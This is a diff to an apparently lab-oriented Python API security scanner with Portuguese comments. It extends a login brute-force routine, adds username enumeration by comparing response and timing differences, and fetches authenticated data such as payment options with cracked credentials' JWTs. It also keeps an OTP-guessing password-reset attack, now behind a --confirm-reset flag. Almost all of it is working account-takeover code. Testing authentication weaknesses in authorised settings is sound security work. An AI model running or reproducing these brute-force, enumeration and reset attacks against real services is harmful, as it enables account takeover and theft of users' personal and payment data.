@@ -2803,21 +2803,44 @@ def _load_wordlist_arg(val, builtin):
     return [x.strip() for x in val.split(",") if x.strip()]
 
 
+def resolve_login_ep(args, spec):
+    """Monta o login_ep a partir de flags manuais (--login-url), que
+    funcionam em qualquer API com ou sem Swagger, ou, na falta delas,
+    autodetectando na spec --openapi. Usado por --brute-login,
+    --enum-users e login_and_dump."""
+    if args.login_url:
+        return {"path": args.login_url, "url": args.login_url,
+                "email_field": args.login_user_field or "email",
+                "password_field": args.login_pass_field or "password",
+                "method": (args.login_method or "POST").upper()}
+    if spec:
+        ep = find_login_endpoint(spec, only_path=args.brute_login_path)
+        if ep:
+            ep.setdefault("method", "POST")
+        return ep
+    return None
+
+
+def _login_url(sc, login_ep):
+    return login_ep.get("url") or (sc.origin + login_ep["path"])
+
+
 def brute_login(sc, login_ep, emails, passwords, threads=20, max_attempts=20000):
     """Tenta cada (email, senha); CWE-307 se achar alguma sem bloqueio."""
-    url = sc.origin + login_ep["path"]
+    url = _login_url(sc, login_ep)
+    method = login_ep.get("method", "POST")
     ef, pf = login_ep["email_field"], login_ep["password_field"]
 
     def post(email, pw):
-        return sc.http.request(url, method="POST",
+        return sc.http.request(url, method=method,
                                raw_body=json.dumps({ef: email, pf: pw}),
                                headers={"Content-Type": "application/json"})
 
     probe = post("geas-" + os.urandom(4).hex() + "@invalid.test", "geas-wrong-" + os.urandom(4).hex())
     fail_sig = (probe.text or "")[:200] if probe and not probe.error else None
     fail_status = probe.status if probe and not probe.error else None
-    print(bold(blue("[*] Brute-force de login (CWE-307): %d email(s) x %d senha(s) em %s"
-                    % (len(emails), len(passwords), login_ep["path"]))))
+    print(bold(blue("[*] Brute-force de login (CWE-307): %d usuario(s)/email(s) x %d senha(s) em %s"
+                    % (len(emails), len(passwords), url))))
 
     def attempt(pair):
         email, pw = pair
@@ -2850,12 +2873,15 @@ def brute_login(sc, login_ep, emails, passwords, threads=20, max_attempts=20000)
     return found
 
 
-def login_and_dump(sc, login_ep, email, password, spec):
+def login_and_dump(sc, login_ep, email, password, spec=None, authed_urls=None):
     """Loga de verdade com a credencial achada, pega o JWT da resposta e
-    busca os endpoints 'current-user' com ele -- pra mostrar o dado
-    exposto de verdade (payment-options, pedidos, etc.), nao so a senha."""
-    url = sc.origin + login_ep["path"]
-    r = sc.http.request(url, method="POST",
+    busca endpoints autenticados com ele -- pra mostrar o dado exposto
+    de verdade (payment-options, pedidos, etc.), nao so a senha. Com
+    spec (--openapi), acha sozinho os endpoints 'current-user'; sem
+    spec, usa authed_urls (--authed-urls), se informado."""
+    url = _login_url(sc, login_ep)
+    method = login_ep.get("method", "POST")
+    r = sc.http.request(url, method=method,
                         raw_body=json.dumps({login_ep["email_field"]: email,
                                             login_ep["password_field"]: password}),
                         headers={"Content-Type": "application/json"})
@@ -2868,17 +2894,88 @@ def login_and_dump(sc, login_ep, email, password, spec):
     token = m.group(0)
     print(green("  [+] JWT obtido para %s" % email))
     hdr = {"Authorization": "Bearer " + token}
-    for e in openapi_endpoints(spec):
-        if e["method"] != "GET" or "current-user" not in e["path"].lower():
-            continue
-        full = sc.origin + e["path"]
+    targets = []
+    if spec:
+        for e in openapi_endpoints(spec):
+            if e["method"] == "GET" and "current-user" in e["path"].lower():
+                targets.append(sc.origin + e["path"])
+    for u in (authed_urls or []):
+        if u not in targets:
+            targets.append(u)
+    for full in targets:
         rr = sc.http.request(full, headers=hdr)
         if rr and not rr.error and rr.status == 200 and rr.length:
-            print("  " + bold(e["path"]) + dim("  (%dB)" % rr.length))
+            print("  " + bold(full) + dim("  (%dB)" % rr.length))
             print("      " + _short(rr.text, 300))
             sens = _scan_sensitive(rr.text) + FLAG_RE.findall(rr.text)
             if sens:
                 print("      " + red(bold("exposto: " + "; ".join(str(x) for x in sens[:6]))))
+
+
+def enum_users(sc, login_ep, candidates, threads=20):
+    """Enumeracao de usuario/e-mail (CWE-204): manda cada candidato com
+    uma senha obviamente errada no endpoint de login e compara a
+    resposta (status/corpo e, em menor grau, tempo) contra a de um
+    usuario inventado -- se a API responde diferente pra login
+    existente x inexistente, ela revela quem tem conta sem precisar
+    acertar a senha. Funciona em qualquer API (com --login-url manual
+    ou autodetectando via --openapi)."""
+    url = _login_url(sc, login_ep)
+    method = login_ep.get("method", "POST")
+    uf, pf = login_ep["email_field"], login_ep["password_field"]
+
+    def probe(user):
+        body = json.dumps({uf: user, pf: "geas-wrong-" + os.urandom(4).hex()})
+        t0 = time.time()
+        r = sc.http.request(url, method=method, raw_body=body,
+                            headers={"Content-Type": "application/json"})
+        return r, time.time() - t0
+
+    fake_user = "geas-" + os.urandom(5).hex() + "@invalid.test"
+    base_r, base_t = probe(fake_user)
+    if base_r is None or base_r.error:
+        print(red("[!] Nao consegui sondar %s pra enumeracao de usuario" % url))
+        return []
+    base_sig = (base_r.status, (base_r.text or "")[:200])
+    print(bold(blue("[*] Enumeracao de usuario/e-mail (CWE-204): %d candidato(s) em %s"
+                    % (len(candidates), url))))
+
+    def attempt(user):
+        r, dt = probe(user)
+        if r is None or r.error:
+            return None
+        sig = (r.status, (r.text or "")[:200])
+        diff_resp = sig != base_sig
+        diff_time = base_t and dt > max(base_t * 1.6, base_t + 0.15)
+        if diff_resp or diff_time:
+            return (user, sig, diff_resp, diff_time, dt)
+        return None
+
+    found, any_timing = [], False
+    with concurrent.futures.ThreadPoolExecutor(max_workers=threads) as ex:
+        for res in ex.map(attempt, candidates):
+            if res:
+                user, sig, diff_resp, diff_time, dt = res
+                found.append(user)
+                reasons = []
+                if diff_resp:
+                    reasons.append("resposta diferente (HTTP %s vs %s do usuario invalido)" % (sig[0], base_sig[0]))
+                if diff_time:
+                    reasons.append("tempo maior (%.2fs vs %.2fs base)" % (dt, base_t))
+                    any_timing = True
+                print(red(bold("  [+] USUARIO/EMAIL EXISTE (provavel): %s" % user)) + dim(" -- " + "; ".join(reasons)))
+                sc.add_finding(template="user-enumeration", name="Enumeracao de usuario/e-mail no login",
+                               severity="medium", type="user-enum", cve=None,
+                               reference=["CWE-204"], matched_at=url,
+                               evidence="%s -- %s" % (user, "; ".join(reasons)),
+                               tags=["auth", "user-enum"])
+                sc._print_hit(sc.findings[-1])
+    if not found:
+        print(dim("    nenhuma diferenca de resposta/tempo pra esses candidatos (login nao parece enumeravel)"))
+    elif any_timing:
+        print(dim("    aviso: parte da deteccao usou tempo de resposta, que e uma heuristica -- "
+                  "rede instavel pode dar falso positivo, confira manualmente"))
+    return found
 
 
 # ----------------------------------------------------------------------------
@@ -2988,7 +3085,7 @@ def brute_otp(sc, confirm_ep, email, new_password, digits=4, threads=20):
         print(red(bold("  [+] OTP ACHADO: %s -- senha resetada pra '%s'" % (code, new_password))))
         sc.add_finding(template="otp-bruteforce", name="Reset de senha via OTP fraco e sem rate-limit",
                        severity="critical", type="broken-auth", cve=None,
-                       reference=["CWE-307", "CWE-640", "CWE-640"], matched_at=url,
+                       reference=["CWE-307", "CWE-640"], matched_at=url,
                        evidence="OTP de %d digitos adivinhado (%s) pra %s" % (digits, code, email),
                        tags=["auth", "broken-auth", "otp"])
         sc._print_hit(sc.findings[-1])
@@ -3046,12 +3143,15 @@ def main():
     ap.add_argument("--openapi", metavar="URL_ou_ARQ",
                     help="le uma spec OpenAPI/Swagger (ex: http://alvo/swagger/v1/swagger.json) e monta "
                          "o inventario de endpoints por grupo, sinalizando sem-auth e candidatos a BOLA")
-    ap.add_argument("--brute-login", metavar="EMAIL[,EMAIL2,...]",
-                    help="Broken Authentication (CWE-307): acha o endpoint de sign-in na spec "
-                         "--openapi e tenta senhas fracas pra cada email (requer --openapi)")
-    ap.add_argument("--brute-passwords", metavar="ARQ",
-                    help="wordlist de senhas pro --brute-login (uma por linha). Sem isso usa uma "
-                         "lista pequena embutida -- numa Pwnbox, use o SecLists: "
+    ap.add_argument("--brute-login", metavar="EMAIL[,EMAIL2,...]_ou_ARQ",
+                    help="Broken Authentication (CWE-307): brute-force de senha. Aceita um email/"
+                         "usuario, uma lista separada por virgula OU um arquivo (wordlist, um por "
+                         "linha) com varios usuarios/emails pra tentar. Acha o endpoint de login "
+                         "via --openapi, ou use --login-url pra apontar na mao em qualquer API")
+    ap.add_argument("--brute-passwords", metavar="ARQ_ou_lista",
+                    help="wordlist de senhas pro --brute-login/--brute-otp: um arquivo (uma por "
+                         "linha) ou lista separada por virgula, igual --brute-login. Sem isso usa "
+                         "uma lista pequena embutida -- numa Pwnbox, use o SecLists: "
                          "/opt/useful/seclists/Passwords/Common-Credentials/xato-net-10-million-passwords-10000.txt")
     ap.add_argument("--brute-login-path", metavar="TRECHO",
                     help="filtra qual endpoint de login usar quando ha mais de um (ex: 'customers' ou 'suppliers')")
@@ -3059,11 +3159,33 @@ def main():
                     help="limite de tentativas no --brute-login (padrao 20000)")
     ap.add_argument("--brute-otp", metavar="EMAIL",
                     help="Broken Authentication via reset de senha (CWE-307/640): dispara o envio "
-                         "do OTP pra esse email e adivinha o codigo (requer --openapi)")
+                         "do OTP pra esse email e adivinha o codigo (requer --openapi). So confirma "
+                         "o reset de verdade (troca a senha) se vier junto com --confirm-reset")
     ap.add_argument("--otp-digits", type=int, default=4,
                     help="tamanho do codigo OTP a adivinhar (padrao 4; 6 digitos = 1 milhao de tentativas)")
     ap.add_argument("--new-password", default="Geas!Reset123",
                     help="senha nova a definir ao achar o OTP (padrao Geas!Reset123)")
+    ap.add_argument("--confirm-reset", action="store_true",
+                    help="autoriza o --brute-otp a de fato confirmar o reset de senha (nesta API, "
+                         "o pedido que confirma o OTP e o mesmo que troca a senha de verdade -- "
+                         "sem essa flag, o --brute-otp so dispara o envio do OTP e para, sem resetar nada)")
+    ap.add_argument("--login-url", metavar="URL",
+                    help="endpoint de login manual (absoluto), pra usar --brute-login/--enum-users "
+                         "em qualquer API, sem precisar de --openapi/Swagger")
+    ap.add_argument("--login-user-field", metavar="NOME",
+                    help="nome do campo de usuario/e-mail no corpo JSON do --login-url (padrao: email)")
+    ap.add_argument("--login-pass-field", metavar="NOME",
+                    help="nome do campo de senha no corpo JSON do --login-url (padrao: password)")
+    ap.add_argument("--login-method", metavar="METODO", default="POST",
+                    help="metodo HTTP do --login-url (padrao POST)")
+    ap.add_argument("--authed-urls", metavar="URL[,URL2,...]",
+                    help="com --brute-login/--brute-otp sem --openapi: URLs autenticadas (GET) pra "
+                         "buscar com o token/sessao obtido no login, em busca de dado sensivel/flag")
+    ap.add_argument("--enum-users", metavar="ARQ_ou_lista",
+                    help="Enumeracao de usuario/e-mail (CWE-204): testa cada candidato (arquivo, um "
+                         "por linha, ou lista separada por virgula) no endpoint de login e compara "
+                         "a resposta/tempo com a de um usuario inventado, sem precisar de senha certa. "
+                         "Usa --openapi pra achar o login ou --login-url pra apontar na mao")
     ap.add_argument("--no-native", action="store_true",
                     help="nao roda as checagens nativas (CSRF, JWT, auth, IDOR de caminho, etc.)")
     ap.add_argument("--test", action="store_true",
@@ -3177,24 +3299,34 @@ def main():
                 eps = openapi_report(spec)
                 seed_openapi_inj_points(sc, eps)
                 print()
-        if args.brute_login:
-            if not spec:
-                print(red("[!] --brute-login precisa de --openapi (pra achar o endpoint de sign-in)"))
-            else:
-                login_ep = find_login_endpoint(spec, only_path=args.brute_login_path)
-                if not login_ep:
-                    print(red("[!] Nao achei endpoint de sign-in/login na spec OpenAPI"))
-                else:
-                    emails = _load_wordlist_arg(args.brute_login, [])
-                    passwords = _load_wordlist_arg(args.brute_passwords, DEFAULT_PASSWORD_LIST)
-                    found = brute_login(sc, login_ep, emails, passwords,
-                                        threads=args.threads, max_attempts=args.brute_max)
-                    for email, pw, _r in found:
-                        login_and_dump(sc, login_ep, email, pw, spec)
-                    print()
+        login_ep = None
+        authed_urls = [u.strip() for u in args.authed_urls.split(",") if u.strip()] if args.authed_urls else None
+        if args.brute_login or args.enum_users:
+            login_ep = resolve_login_ep(args, spec)
+            if not login_ep:
+                print(red("[!] Nao achei endpoint de login -- use --openapi ou aponte na mao com --login-url"))
+        if args.enum_users and login_ep:
+            candidates = _load_wordlist_arg(args.enum_users, [])
+            enum_users(sc, login_ep, candidates, threads=args.threads)
+            print()
+        if args.brute_login and login_ep:
+            emails = _load_wordlist_arg(args.brute_login, [])
+            passwords = _load_wordlist_arg(args.brute_passwords, DEFAULT_PASSWORD_LIST)
+            found = brute_login(sc, login_ep, emails, passwords,
+                                threads=args.threads, max_attempts=args.brute_max)
+            for email, pw, _r in found:
+                login_and_dump(sc, login_ep, email, pw, spec=spec, authed_urls=authed_urls)
+            print()
         if args.brute_otp:
             if not spec:
                 print(red("[!] --brute-otp precisa de --openapi (pra achar os endpoints de reset)"))
+            elif not args.confirm_reset:
+                print(yellow("[!] --brute-otp troca a senha de verdade ao confirmar o OTP (essa API nao "
+                             "tem um passo de 'so verificar' separado do reset). Rode de novo com "
+                             "--confirm-reset se quiser ir até o fim; por ora so disparo o envio do OTP."))
+                send_eps, _confirm_ep = find_otp_endpoints(spec)
+                trigger_otp_send(sc, send_eps, args.brute_otp)
+                print()
             else:
                 send_eps, confirm_ep = find_otp_endpoints(spec)
                 if not send_eps and not confirm_ep:
@@ -3204,9 +3336,10 @@ def main():
                     found = brute_otp(sc, confirm_ep, args.brute_otp, args.new_password,
                                       digits=args.otp_digits, threads=args.threads)
                     if found:
-                        login_ep = find_login_endpoint(spec, only_path=args.brute_login_path)
-                        if login_ep:
-                            login_and_dump(sc, login_ep, args.brute_otp, args.new_password, spec)
+                        otp_login_ep = resolve_login_ep(args, spec)
+                        if otp_login_ep:
+                            login_and_dump(sc, otp_login_ep, args.brute_otp, args.new_password,
+                                          spec=spec, authed_urls=authed_urls)
                     print()
         sc.run_param_mining()
         if sc.do_templates:
